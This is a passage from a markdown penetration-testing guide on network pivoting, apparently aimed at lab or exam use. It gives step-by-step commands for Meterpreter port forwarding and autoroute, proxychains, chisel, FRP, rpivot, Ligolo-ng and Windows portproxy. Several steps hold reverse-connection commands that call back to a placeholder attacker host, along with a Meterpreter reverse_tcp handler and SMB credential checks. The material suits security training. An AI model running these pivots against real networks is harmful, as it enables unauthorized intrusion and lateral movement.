+<b>Initiator:</b> the session carries the traffic; the listener is on <b>Kali</b>.<br /><b>Look for:</b> the forward in <code>portfwd list</code> and a service response.<br /><b>Decision:</b> one TCP port → portfwd. A subnet → autoroute (Step 54).<br /><b>Next:</b> enumerate the single service.<br /><b>Common mistake:</b> expecting UDP support — portfwd is TCP only.<br /><b>Evidence:</b> the portfwd listing and the response.
+
+### Step 53 — Meterpreter reverse portfwd where supported
+
+<b>Priority:</b> Conditional · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Create a pivot-side listener that relays back to Kali with Meterpreter's reverse portfwd.
+
+<b>Prerequisites:</b> reverse <code>portfwd</code> support depends on the Meterpreter version and target platform; check <code>portfwd -h</code> in your session. Not executed for this note.
+
+```bash
+portfwd -h
+portfwd add -R -l <LOCAL_PORT> -p <REMOTE_PORT> -L <ATTACKER_IP>
+portfwd list
+portfwd delete -l <LOCAL_PORT>
+```
+
+<b>Initiator:</b> the session creates a listener on the <b>pivot</b> at <code><REMOTE_PORT></code>; connections there go to <code><ATTACKER_IP>:<LOCAL_PORT></code>.<br /><b>Look for:</b> the reverse forward listed and reachable from the pivot.<br /><b>Decision:</b> unsupported flag → use Plink reverse (Step 36) or Chisel reverse (Step 18).<br /><b>Next:</b> serve your payload from Kali.<br /><b>Common mistake:</b> using <code>-r</code> for the reverse case — <code>-L</code> names the attacker host to connect back to.<br /><b>Evidence:</b> the <code>portfwd -h</code> output showing <code>-R</code> and the reverse entry.
+
+### Step 54 — Autoroute a subnet
+
+<b>Priority:</b> Core · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Teach Metasploit modules a whole internal subnet through the Meterpreter session.
+
+<b>Prerequisites:</b> Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.
+
+```bash
+# inside meterpreter
+run autoroute -s <INTERNAL_SUBNET>
+run autoroute -p
+# back in msfconsole
+route print
+route delete <INTERNAL_SUBNET> 1
+```
+
+<b>Initiator:</b> the route is installed in the Metasploit framework, not the Kali kernel.<br /><b>Look for:</b> the subnet in <code>run autoroute -p</code> and <code>route print</code>.<br /><b>Decision:</b> this is why autoroute is not a portfwd: it lets Metasploit modules reach any port on the subnet through the session.<br /><b>Next:</b> Step 56 to scan, or Step 55 for non-Metasploit tools.<br /><b>Common mistake:</b> expecting <code>curl</code> outside Metasploit to use an autoroute — it will not.<br /><b>Evidence:</b> the route listing with the session number.
+
+### Step 55 — SOCKS proxy module and proxychains
+
+<b>Priority:</b> Core · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Start a Metasploit SOCKS proxy so external tools can use the session.
+
+<b>Prerequisites:</b> Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.
+
+```bash
+# in msfconsole
+use auxiliary/server/socks_proxy
+set SRVPORT <SOCKS_PORT>
+set VERSION 5
+run
+jobs
+# verify from a Kali shell after adding socks5 127.0.0.1 <SOCKS_PORT> to proxychains
+proxychains4 -q curl -s -o /dev/null -w "%{http_code}\n" http://<INTERNAL_IP>/
+# cleanup in msfconsole: kill the job id shown by jobs
+jobs -K
+```
+
+<b>Initiator:</b> Metasploit listens on <b>Kali</b> <code><SOCKS_PORT></code> and exits through the session.<br /><b>Look for:</b> the job running and a real HTTP status code through proxychains.<br /><b>Decision:</b> need tools outside Metasploit → SOCKS proxy; only Metasploit modules → autoroute alone is enough.<br /><b>Next:</b> Step 58 for proxychains details.<br /><b>Common mistake:</b> forgetting <code>set VERSION 5</code> when the config says <code>socks5</code>.<br /><b>Evidence:</b> the job listing and the proxied request.
+
+### Step 56 — Scan the internal network through Meterpreter
+
+<b>Priority:</b> Core · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Scan the internal host with the correct scan type for autoroute or SOCKS.
+
+<b>Prerequisites:</b> Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.
+
+```bash
+# inside msfconsole, using the autoroute from Step 54
+use auxiliary/scanner/portscan/tcp
+set RHOSTS <INTERNAL_IP>
+set PORTS <TARGET_PORT>
+set THREADS 8
+run
+# or from a shell, through the SOCKS module from Step 55
+proxychains4 -q nmap -Pn -sT -p <TARGET_PORT> <INTERNAL_IP>
+```
+
+<b>Look for:</b> open ports reported for the internal address.<br /><b>Decision:</b> module scan uses autoroute; nmap through SOCKS needs <code>-sT -Pn</code> because SYN and ICMP are not proxied.<br /><b>Next:</b> enumerate the discovered service.<br /><b>Common mistake:</b> running <code>nmap -sS</code> without proxychains and expecting the autoroute to apply.<br /><b>Evidence:</b> the port scan output.
+
+### Step 57 — Meterpreter session management and cleanup
+
+<b>Priority:</b> Core · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Remove forwards, routes and SOCKS jobs before closing the session.
+
+<b>Prerequisites:</b> Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.
+
+```bash
+sessions -l
+sessions -i 1
+background
+portfwd list
+portfwd delete -l <REMOTE_PORT>
+route delete <INTERNAL_SUBNET> 1
+jobs
+jobs -K
+```
+
+<b>Look for:</b> all forwards and routes removed and only intended sessions left.<br /><b>Decision:</b> <code>jobs -K</code> kills every job — use it only when the framework is dedicated to this pivot.<br /><b>Next:</b> close the session when finished.<br /><b>Common mistake:</b> leaving a SOCKS job running after the session dies; it will accept connections and drop them.<br /><b>Evidence:</b> empty <code>portfwd list</code> and <code>route print</code>.
+
+## 10. Proxychains and SOCKS Routing
+
+### Step 58 — Install and configure proxychains4
+
+<b>Priority:</b> Core · <b>Run on:</b> Kali · <b>Status:</b> Syntax Checked
+
+<b>Purpose:</b> Install proxychains4 and add a single SOCKS entry with a reversible config backup.
+
+<b>Prerequisites:</b> <code>proxychains4</code> may need <code>sudo apt install proxychains4</code>. The config shown is the minimum needed for lab use.
+
+```bash
+sudo apt install -y proxychains4
+sudo cp /etc/proxychains4.conf /etc/proxychains4.conf.bak
+printf 'socks5 127.0.0.1 %s\n' '<SOCKS_PORT>' | sudo tee -a /etc/proxychains4.conf
+tail -n 5 /etc/proxychains4.conf
+# rollback
+sudo mv /etc/proxychains4.conf.bak /etc/proxychains4.conf
+```
+
+<b>Look for:</b> the <code>socks5 127.0.0.1 <SOCKS_PORT></code> line as the last active proxy entry.<br /><b>Decision:</b> keep a backup — a malformed config breaks every proxied command.<br /><b>Next:</b> Step 59 or 60.<br /><b>Common mistake:</b> adding a second proxy line while an old one is still active; proxychains will try both.<br /><b>Evidence:</b> the config tail and a successful proxied request.
+
+### Step 59 — Chain modes and proxy_dns
+
+<b>Priority:</b> Conditional · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Choose one chain mode and decide whether DNS should go through the proxy.
+
+<b>Prerequisites:</b> edit <code>/etc/proxychains4.conf</code> as root; only one chain mode should be active. Not applied to a live config for this note.
+
+```bash
+sudo nano /etc/proxychains4.conf
+# strict_chain   -> use proxies in the listed order; all must work
+# dynamic_chain  -> skip dead proxies, keep the listed order
+# random_chain   -> pick a random proxy per connection (not for deterministic exams)
+# proxy_dns      -> route DNS through the proxy; comment out to use local DNS
+# socks4 127.0.0.1 <SOCKS_PORT>   vs   socks5 127.0.0.1 <SOCKS_PORT>
+proxychains4 -q curl -s -o /dev/null -w "%{http_code}\n" http://<INTERNAL_IP>/
+```
+
+<b>Look for:</b> a successful request with exactly one chain mode uncommented.<br /><b>Decision:</b> one hop → <code>dynamic_chain</code> is the safest default. Names inside the internal network fail → enable <code>proxy_dns</code> or use IPs.<br /><b>Next:</b> Step 60.<br /><b>Common mistake:</b> leaving <code>strict_chain</code> and <code>dynamic_chain</code> both enabled — only one mode should be active, or proxy order becomes unpredictable.<br /><b>Evidence:</b> the active config lines.
+
+### Step 60 — Nmap through SOCKS
+
+<b>Priority:</b> Core · <b>Run on:</b> Kali · <b>Status:</b> Syntax Checked
+
+<b>Purpose:</b> Use a TCP connect scan with -Pn because SOCKS does not carry SYN scans or ICMP.
+
+<b>Prerequisites:</b> Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.
+
+```bash
+proxychains4 -q nmap -Pn -sT -sV -p <TARGET_PORT> <INTERNAL_IP>
+proxychains4 -q nmap -Pn -sT --open -p 1-1000 <INTERNAL_IP>
+```
+
+<b>Look for:</b> open ports reported for the internal host.<br /><b>Decision:</b> SOCKS carries TCP connect only → <code>-sT</code>, never <code>-sS</code>; ICMP is not proxied → always <code>-Pn</code>.<br /><b>Next:</b> enumerate with NetExec.<br /><b>Common mistake:</b> interpreting "all ports filtered" as a dead host when SYN scans were used.<br /><b>Evidence:</b> the proxied nmap output.
+
+### Step 61 — NetExec and other TCP tools through SOCKS
+
+<b>Priority:</b> Core · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Run TCP-based tools through the SOCKS proxy and spot tools that ignore it.
+
+<b>Prerequisites:</b> NetExec uses TCP for SMB, so it works through SOCKS; Kerberos and some LDAP paths may need extra flags. Not executed through a live proxy for this note.
+
+```bash
+proxychains4 -q nxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>
+proxychains4 -q curl -I http://<INTERNAL_IP>/
+proxychains4 -q wget -qO- http://<INTERNAL_IP>/ | head -n 20
+```
+
+<b>Look for:</b> a valid SMB response, HTTP headers, and page content.<br /><b>Decision:</b> a tool ignores proxychains → use Ligolo-ng (Step 23) so the tool sees a real route.<br /><b>Next:</b> capture what you find.<br /><b>Common mistake:</b> assuming every tool honours the proxy environment — Go and some static binaries often do not.<br /><b>Evidence:</b> the successful proxied output.
+
+### Step 62 — Browser through the SOCKS proxy
+
+<b>Priority:</b> Conditional · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Point Firefox at the SOCKS listener for interactive internal web work.
+
+<b>Prerequisites:</b> Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.
+
+```bash
+proxychains4 firefox
+proxychains4 -q curl --proxy socks5://127.0.0.1:<SOCKS_PORT> -I http://<INTERNAL_IP>/
+```
+
+<b>Look for:</b> the internal web service loading in the browser.<br /><b>Decision:</b> prefer Firefox manual proxy settings (SOCKS5 host <code>127.0.0.1</code>, port <code><SOCKS_PORT></code>, "Proxy DNS when using SOCKS v5") for interactive work.<br /><b>Next:</b> browse and note application paths.<br /><b>Common mistake:</b> expecting browser traffic to use proxychains automatically — it needs either the wrapper or manual settings.<br /><b>Evidence:</b> the page title and URL.
+
+### Step 63 — Proxychains troubleshooting
+
+<b>Priority:</b> Core · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Check the listener, config and scan flags before blaming proxychains itself.
+
+<b>Prerequisites:</b> Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.
+
+```bash
+curl --socks5 127.0.0.1:<SOCKS_PORT> -s -o /dev/null -w "%{http_code}\n" http://<INTERNAL_IP>/
+ss -tlnp | grep <SOCKS_PORT>
+tail -n 5 /etc/proxychains4.conf
+proxychains4 nmap -Pn -sT -p <TARGET_PORT> <INTERNAL_IP>
+```
+
+<b>Look for:</b> a real status code from the direct SOCKS request and a listening proxy.<br /><b>Decision:</b> DNS fails → use IPs or <code>proxy_dns</code>. Timeout → the SOCKS listener is down or the pivot cannot reach the target. SYN scan fails → use <code>-sT</code>.<br /><b>Next:</b> fix the specific cause rather than switching tools blindly.<br /><b>Common mistake:</b> blaming proxychains when the pivot itself cannot reach <code><INTERNAL_IP></code>.<br /><b>Evidence:</b> the direct SOCKS request and the proxy config.
+
+## 11. Additional Tools
+
+### Step 64 — sshuttle for transparent subnet routing
+
+<b>Priority:</b> Conditional · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Route a whole subnet into the Kali kernel with sshuttle so tools need no proxy prefix.
+
+<b>Prerequisites:</b> root on Kali, SSH access to the pivot, and Python on the pivot. Not installed or run for this note.
+
+```bash
+sudo sshuttle -r <USERNAME>@<PIVOT_IP> <INTERNAL_SUBNET>
+# tools then run with no proxychains prefix
+nmap -Pn -sT -p <TARGET_PORT> <INTERNAL_IP>
+# cleanup: Ctrl-C in the sshuttle terminal
+```
+
+<b>Initiator:</b> Kali; a transparent route is installed in the <b>Kali kernel</b>.<br /><b>Look for:</b> <code>c : Connected to server</code> and direct tool access to the internal host.<br /><b>Decision:</b> need every tool to work without modification → sshuttle. No root or no SSH → SOCKS.<br /><b>Next:</b> enumerate normally.<br /><b>Common mistake:</b> routing the pivot's own <code>/24</code> instead of <code><INTERNAL_SUBNET></code>.<br /><b>Evidence:</b> the connection line and a direct internal request.
+
+### Step 65 — gost SOCKS and port forwarding
+
+<b>Priority:</b> Advanced · <b>Run on:</b> either · <b>Status:</b> Environment Dependent
+
+<b>Purpose:</b> Use gost as an advanced single-binary SOCKS and TCP forward option.
+
+<b>Prerequisites:</b> gost v3 syntax is used here; v2 uses different flags. Verify with <code>gost -h</code> on your build. Not installed or run for this note.
+
+```bash
+# on Kali: SOCKS5 server
+gost -L socks5://:<SOCKS_PORT>
+# on Kali: single TCP forward to an internal service reachable from this host
+gost -L tcp://:<REMOTE_PORT>/<INTERNAL_IP>:<TARGET_PORT>
+ss -tlnp | grep -E '<SOCKS_PORT>|<REMOTE_PORT>'
+# cleanup: Ctrl-C
+```
+
+<b>Initiator:</b> gost listens on the host where you start it.<br /><b>Look for:</b> listeners on the chosen ports and a working request.<br /><b>Decision:</b> use gost when you need SOCKS plus port forwarding in one binary and Chisel is unavailable.<br /><b>Next:</b> point proxychains at <code><SOCKS_PORT></code>.<br /><b>Common mistake:</b> copying v2 flags into v3 and getting "unknown flag" errors.<br /><b>Evidence:</b> the listening sockets and the request.
+
+### Step 66 — FRP reverse proxy
+
+<b>Priority:</b> Advanced · <b>Run on:</b> either · <b>Status:</b> Environment Dependent
+
+<b>Purpose:</b> Use FRP when a restricted pivot may dial one Kali port and Chisel is unavailable.
+
+<b>Prerequisites:</b> FRP v2 TOML syntax is shown; v1 used INI and different keys. Both ends need the same version. This was not deployed for this note.
+
+```bash
+# on Kali (frps.toml)
+cat > /tmp/frps.toml <<'EOF'
+bindPort = <REMOTE_PORT>
+auth.token = "<PASSWORD>"
+EOF
+frps -c /tmp/frps.toml
+```
+
+```bash
+# on the Linux pivot (frpc.toml)
+cat > /tmp/frpc.toml <<'EOF'
+serverAddr = "<ATTACKER_IP>"
+serverPort = <REMOTE_PORT>
+auth.token = "<PASSWORD>"
+[[proxies]]
+name = "internal-service"
+type = "tcp"
+localIP = "<INTERNAL_IP>"
+localPort = <TARGET_PORT>
+remotePort = <LOCAL_PORT>
+EOF
+frpc -c /tmp/frpc.toml
+curl -v http://127.0.0.1:<LOCAL_PORT>/
+# cleanup: stop frpc then frps
+```
+
+<b>Initiator:</b> the pivot's <code>frpc</code> connects out to Kali's <code>frps</code>; the usable port is on <b>Kali</b>.<br /><b>Look for:</b> <code>frps</code> logging a new proxy and a service response on <code><LOCAL_PORT></code>.<br /><b>Decision:</b> genuinely restricted outbound but TCP egress to one port allowed → FRP is an option; otherwise Chisel reverse is simpler.<br /><b>Next:</b> enumerate the forwarded service.<br /><b>Common mistake:</b> mismatching versions or tokens between client and server.<br /><b>Evidence:</b> the frps proxy registration line and the response.
+
+### Step 67 — Rpivot reverse SOCKS
+
+<b>Priority:</b> Advanced · <b>Run on:</b> either · <b>Status:</b> Environment Dependent
+
+<b>Purpose:</b> Treat rpivot as an optional reverse SOCKS4 fallback with version-dependent flags.
+
+<b>Prerequisites:</b> rpivot's upstream scripts are <code>server.py</code> and <code>client.py</code>; some forks still need Python 2. Check <code>python3 server.py --help</code> and <code>python3 client.py --help</code> before use. It creates SOCKS4, not SOCKS5. Not installed or run for this note.
+
+```bash
+# on Kali: reverse listener that creates SOCKS4 on 127.0.0.1:<SOCKS_PORT>
+python3 server.py --server-port <REMOTE_PORT> --server-ip 0.0.0.0 --proxy-ip 127.0.0.1 --proxy-port <SOCKS_PORT>
+# on the pivot: client that dials back to Kali
+python3 client.py --server-ip <ATTACKER_IP> --server-port <REMOTE_PORT>
+# verify on Kali
+ss -tlnp | grep <SOCKS_PORT>
+curl --socks4 127.0.0.1:<SOCKS_PORT> -s -o /dev/null -w "%{http_code}\n" http://<INTERNAL_IP>/
+# cleanup: stop both Python processes
+```
+
+<b>Initiator:</b> the pivot connects back to Kali; the SOCKS4 listener is on <b>Kali</b>.<br /><b>Look for:</b> a client registration in the server output and a real HTTP status code.<br /><b>Decision:</b> mark this optional — Chisel reverse SOCKS is faster to set up and better maintained.<br /><b>Next:</b> configure proxychains with <code>socks4 127.0.0.1 <SOCKS_PORT></code>.<br /><b>Common mistake:</b> running the client on Kali and the server on the pivot — the roles are reversed; using <code>--socks5</code> against a SOCKS4 listener also fails.<br /><b>Evidence:</b> the server registration line and the proxied request.
+
+### Step 68 — Ncat --proxy chain and cleanup
+
+<b>Priority:</b> Advanced · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Use Ncat's own SOCKS support for a one-off TCP check without proxychains.
+
+<b>Prerequisites:</b> Ncat (not OpenBSD nc) is required for <code>--proxy</code>. Not executed for this note.
+
+```bash
+ncat --proxy 127.0.0.1:<SOCKS_PORT> --proxy-type socks5 <INTERNAL_IP> <TARGET_PORT>
+ncat --proxy 127.0.0.1:<SOCKS_PORT> --proxy-type socks5 -v <INTERNAL_IP> <TARGET_PORT>
+# cleanup: close the Ncat session
+```
+
+<b>Initiator:</b> Kali; Ncat itself makes the SOCKS connection, so no proxychains is needed.<br /><b>Look for:</b> a connection banner from the internal service.<br /><b>Decision:</b> one-off TCP check → Ncat <code>--proxy</code>; repeated tools → proxychains.<br /><b>Next:</b> enumerate the service.<br /><b>Common mistake:</b> trying <code>--proxy</code> with OpenBSD <code>nc</code>.<br /><b>Evidence:</b> the Ncat output showing the connected address.
+
+## 12. Complete Practical Scenarios
+
+### Step 69 — Scenario 1: Linux pivot to internal Windows machine
+
+<b>Priority:</b> Core · <b>Run on:</b> either · <b>Status:</b> Documented
+
+<b>Purpose:</b> Follow the full discovery-to-SMB sequence through a Linux chisel pivot.
+
+<b>Prerequisites:</b> a shell on the Linux pivot and a copy of chisel on it. This sequence was not executed against a lab; it is an ordered recipe.
+
+```bash
+# 1 [PIVOT] discover the internal network
+ip -br addr
+ip route
+ip neigh show dev <INTERFACE>
+ss -tlnp
+# 2 [KALI] start the reverse SOCKS server
+chisel server -p <LOCAL_PORT> --reverse --socks5
+# 3 [PIVOT] connect back to Kali
+chisel client <ATTACKER_IP>:<LOCAL_PORT> R:socks
+# 4 [KALI] verify reachability, then scan and enumerate the Windows host
+ss -tlnp | grep 1080
+curl --socks5 127.0.0.1:1080 -s -o /dev/null -w "%{http_code}\n" http://<INTERNAL_IP>/
+proxychains4 -q nmap -Pn -sT -sV -p 445,3389 <INTERNAL_IP>
+proxychains4 -q nxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>
+# 5 [KALI] cleanup: stop the pivot client, then the Kali server
+```
+
+<b>Look for:</b> neighbours on the internal interface, a SOCKS listener on Kali, an open 445 on <code><INTERNAL_IP></code>, and a valid SMB response.<br /><b>Decision:</b> no SMB response but port open → check SMB signing and credentials, not the tunnel.<br /><b>Next:</b> use the credential you found.<br /><b>Common mistake:</b> skipping step 1 and guessing the internal subnet.<br /><b>Evidence:</b> the discovery output, the chisel logs, and the nxc result.
+
+### Step 70 — Scenario 2: Windows pivot to internal network
+
+<b>Priority:</b> Core · <b>Run on:</b> Windows · <b>Status:</b> Documented
+
+<b>Purpose:</b> Follow the native Windows portproxy sequence to reach one internal service.
+
+<b>Prerequisites:</b> elevated shell on the Windows pivot; portproxy and firewall changes need local admin. Not executed for this note.
+
+```powershell
+# 1 [WINDOWS PIVOT] identify internal interfaces and routes
+Get-NetIPConfiguration | Select-Object InterfaceAlias, IPv4Address
+Get-NetRoute | Select-Object DestinationPrefix, NextHop
+Get-NetNeighbor | Select-Object IPAddress, State
+```
+
+```cmd
+:: 2 [WINDOWS PIVOT, ADMIN] forward one internal port and allow Kali
+netsh interface portproxy add v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0 connectport=<TARGET_PORT> connectaddress=<INTERNAL_IP>
+netsh advfirewall firewall add rule name="pivot-<LOCAL_PORT>" dir=in action=allow protocol=TCP localport=<LOCAL_PORT> remoteip=<ATTACKER_IP>
+netsh interface portproxy show all
+```
+
+```bash
+# 3 [KALI] access the internal service directly
+curl -v http://<PIVOT_IP>:<LOCAL_PORT>/
+nc -vz <PIVOT_IP> <LOCAL_PORT>
+# 4 [WINDOWS PIVOT, ADMIN] cleanup
+netsh interface portproxy delete v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0
+netsh advfirewall firewall delete rule name="pivot-<LOCAL_PORT>"
+```
+
+<b>Look for:</b> the rule in <code>show all</code> and a service response from Kali.<br /><b>Decision:</b> many ports needed → use the Windows Ligolo-ng agent (Step 25) instead of stacking portproxy rules.<br /><b>Next:</b> enumerate the forwarded service.<br /><b>Common mistake:</b> forgetting the firewall rule or running the shell non-elevated.<br /><b>Evidence:</b> the portproxy listing and the Kali-side response.
+
+### Step 71 — Scenario 3: SOCKS pivoting and internal enumeration
+
+<b>Priority:</b> Core · <b>Run on:</b> either · <b>Status:</b> Documented
+
+<b>Purpose:</b> Establish SOCKS, configure proxychains and enumerate the internal host in order.
+
+<b>Prerequisites:</b> Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.
+
+```bash
+# 1 [KALI] establish SOCKS (SSH variant shown; chisel variant is Step 16)
+ssh -D <SOCKS_PORT> -N -f <USERNAME>@<PIVOT_IP>
+ss -tlnp | grep <SOCKS_PORT>
+# 2 [KALI] configure proxychains entry
+printf 'socks5 127.0.0.1 %s\n' '<SOCKS_PORT>' | sudo tee -a /etc/proxychains4.conf
+# 3 [KALI] scan and enumerate through SOCKS
+proxychains4 -q nmap -Pn -sT -sV -p 445,3389 <INTERNAL_IP>
+proxychains4 -q nxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>
+# 4 [KALI] verify and cleanup
+curl --socks5 127.0.0.1:<SOCKS_PORT> -s -o /dev/null -w "%{http_code}\n" http://<INTERNAL_IP>/
+fuser -k <SOCKS_PORT>/tcp
+```
+
+<b>Look for:</b> a listening SOCKS port, open TCP ports, and a valid SMB response.<br /><b>Decision:</b> tool ignores proxychains → switch to Ligolo-ng (Scenario 4).<br /><b>Next:</b> act on the credentials or hosts found.<br /><b>Common mistake:</b> using <code>-sS</code> or omitting <code>-Pn</code>.<br /><b>Evidence:</b> the nmap and nxc output with the proxy config line.
+
+### Step 72 — Scenario 4: Full subnet pivoting with Ligolo-ng
+
+<b>Priority:</b> Advanced · <b>Run on:</b> either · <b>Status:</b> Documented
+
+<b>Purpose:</b> Build a TUN route with Ligolo-ng and enumerate the subnet with direct tools.
+
+<b>Prerequisites:</b> root on Kali for the TUN and route, and a deployed agent on a Linux or Windows pivot. Not executed for this note.
+
+```bash
+# 1 [KALI] start the proxy
+./proxy -l 0.0.0.0 -p <LOCAL_PORT> --autocert
+# 2 [PIVOT] connect the agent back to Kali
+./agent -connect <ATTACKER_IP>:<LOCAL_PORT> -ignore-cert
+# 3 [KALI, proxy console] select the session, create the TUN, add the route, start forwarding
+session
+# choose the listed agent number
+interface_create --name <INTERFACE>
+route_add --name <INTERFACE> --route <INTERNAL_SUBNET>
+tunnel_start --tun <INTERFACE>
+# 4 [KALI, shell] verify the route
+ip route get <INTERNAL_IP>
+# 5 [KALI] enumerate with no proxychains prefix
+nmap -Pn -sT -p 445,3389 <INTERNAL_IP>
+nxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>
+# 6 [KALI, proxy console] cleanup
+route_del --route <INTERNAL_SUBNET>
+tunnel_stop
+ifdel --name <INTERFACE>
+```
+
+<b>Look for:</b> a TUN interface, a route via <code><INTERFACE></code>, and direct tool access to the internal host.<br /><b>Decision:</b> nmap works directly but another tool fails → that tool bypasses the system route; use SOCKS for it.<br /><b>Next:</b> continue enumeration across the subnet.<br /><b>Common mistake:</b> forgetting <code>route_add</code> and blaming the TUN when no traffic flows.<br /><b>Evidence:</b> the interface creation, route output, and enumeration results.
+
+### Step 73 — Scenario 5: Meterpreter pivoting
+
+<b>Priority:</b> Core · <b>Run on:</b> Kali · <b>Status:</b> Documented
+
+<b>Purpose:</b> Combine portfwd, autoroute and SOCKS from an existing Meterpreter session.
+
+<b>Prerequisites:</b> Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.
+
+```bash
+# 1 [KALI] handler, then a Meterpreter session on the pivot (Steps 51)
+msfconsole -q
+use exploit/multi/handler
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST <ATTACKER_IP>
+set LPORT <LOCAL_PORT>
+run
+# 2 [METERPRETER] one port with portfwd on a port distinct from the callback listener
+portfwd add -l <REMOTE_PORT> -p <TARGET_PORT> -r <INTERNAL_IP>
+portfwd list
+# 3 [METERPRETER] whole subnet with autoroute
+run autoroute -s <INTERNAL_SUBNET>
+run autoroute -p
+# 4 [KALI shell] access the forwarded port and scan via proxychains after Step 55
+curl -v http://127.0.0.1:<REMOTE_PORT>/
+proxychains4 -q nmap -Pn -sT -p <TARGET_PORT> <INTERNAL_IP>
+# 5 [METERPRETER] cleanup
+portfwd delete -l <REMOTE_PORT>
+route delete <INTERNAL_SUBNET> 1
+```
+
+<b>Look for:</b> the portfwd entry, the autoroute entry, and a service response on Kali.<br /><b>Decision:</b> <b>portfwd</b> forwards one TCP port and works for tools outside Metasploit; <b>autoroute</b> teaches Metasploit modules a subnet and does nothing for external tools. Use both when needed.<br /><b>Next:</b> compare with a SOCKS module (Step 55) for non-Metasploit tools.<br /><b>Common mistake:</b> expecting autoroute to make <code>curl</code> work outside msfconsole.<br /><b>Evidence:</b> both listings and the internal response.
+
+### Step 74 — Scenario 6: Reverse port forwarding from a restricted pivot
+
+<b>Priority:</b> Advanced · <b>Run on:</b> pivot · <b>Status:</b> Documented
+
+<b>Purpose:</b> Use reverse SSH or chisel when the pivot can dial out but cannot accept inbound.
+
+<b>Prerequisites:</b> inbound connections to the pivot are blocked, but it can reach Kali on one TCP port. Not executed for this note.
+
+```bash
+# 1 [PIVOT] start the reverse SSH tunnel; the listener appears on Kali
+ssh -N -R <REMOTE_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<ATTACKER_IP>
+# 2 [KALI] verify the port now exists locally
+ss -tlnp | grep <REMOTE_PORT>
+curl -v http://127.0.0.1:<REMOTE_PORT>/
+# 3 alternative [KALI] chisel reverse server, [PIVOT] client
+chisel server -p <LOCAL_PORT> --reverse
+chisel client <ATTACKER_IP>:<LOCAL_PORT> R:<REMOTE_PORT>:<INTERNAL_IP>:<TARGET_PORT>
+# 4 [KALI] cleanup: close sessions and fuser -k <REMOTE_PORT>/tcp
+```
+
+<b>Initiator:</b> the pivot; all usable listeners are on <b>Kali</b>.<br /><b>Look for:</b> a local listener on Kali and a response from the internal service behind the pivot.<br /><b>Decision:</b> SSH available → reverse <code>-R</code>; no SSH → chisel reverse. Both need outbound TCP from the pivot.<br /><b>Next:</b> enumerate the service directly from Kali.<br /><b>Common mistake:</b> running the SSH client on Kali, which creates a forward in the wrong direction.<br /><b>Evidence:</b> the listener check and the service response.
+
+## 13. Troubleshooting
+
+| Symptom | Cause | Fix |
+| --- | --- | --- |
+| <code>connection refused</code> on the listener | Service bound to 127.0.0.1 | Rebind to 0.0.0.0 or use <code>ssh -L</code> |
+| Tunnel connects but tools time out | Pivot cannot reach the target, or wrong bind address | Test from the pivot itself first (<code>nc -vz <INTERNAL_IP> <TARGET_PORT></code>) |
+| proxychains: <code>connection timed out</code> | SOCKS not running / wrong port | Check <code>ss -tlnp</code>, fix the config |
+| nmap finds nothing through proxy | SYN scan / ICMP | <code>-sT -Pn</code> |
+| DNS fails through proxy | UDP not proxied | <code>proxy_dns</code>, or use IPs |
+| <code>-R</code> listener only local to pivot | <code>GatewayPorts no</code> | Use chisel or <code>0.0.0.0:</code> if the server permits |
+| chisel <code>R:</code> rejected | Server lacks <code>--reverse</code> | Restart with the flag |
+| Ligolo-ng TUN permission denied | Proxy not root / no CAP_NET_ADMIN | Run <code>proxy</code> with <code>sudo</code> |
+| Ligolo-ng route present but no traffic | <code>route_add</code> or <code>tunnel_start</code> missing in the console | Run <code>route_add --name <INTERFACE> --route <INTERNAL_SUBNET></code> and <code>tunnel_start --tun <INTERFACE></code> |
+| sshuttle exits immediately | No root / no python on pivot | Run with <code>sudo</code>, or use SOCKS |
+| netsh rule works locally only | Firewall rule missing or non-elevated shell | Add the inbound rule from an admin prompt |
+| DNAT opens then stalls | No SNAT/MASQUERADE for return traffic | Add Step 48 |
+| Tool ignores proxychains | Static binary / Go binary ignores LD_PRELOAD | Use Ligolo-ng TUN |
+| Ncat <code>--proxy</code> unknown option | Using OpenBSD nc | Use Ncat |
+| Netcat <code>-e</code> rejected | OpenBSD nc has no -e | Use traditional nc or ncat |
+
+## 14. Cleanup and Rollback
+
+### Step 75 — Consolidated tunnel and route cleanup
+
+<b>Priority:</b> Core · <b>Run on:</b> either · <b>Status:</b> Documented
+
+<b>Purpose:</b> Remove listeners, routes, firewall rules and configs from every machine that owns them.
+
+<b>Prerequisites:</b> run each line on the machine that owns the object. This checklist prevents a dead pivot from continuing to attract traffic.
+
+```bash
+# [Kali] SOCKS and port listeners
+fuser -k <SOCKS_PORT>/tcp
+fuser -k <LOCAL_PORT>/tcp
+# [Kali] Ligolo-ng console: route_del --route <INTERNAL_SUBNET>; tunnel_stop; ifdel --name <INTERFACE>
+# manual kernel-route alternative only if you added one by hand:
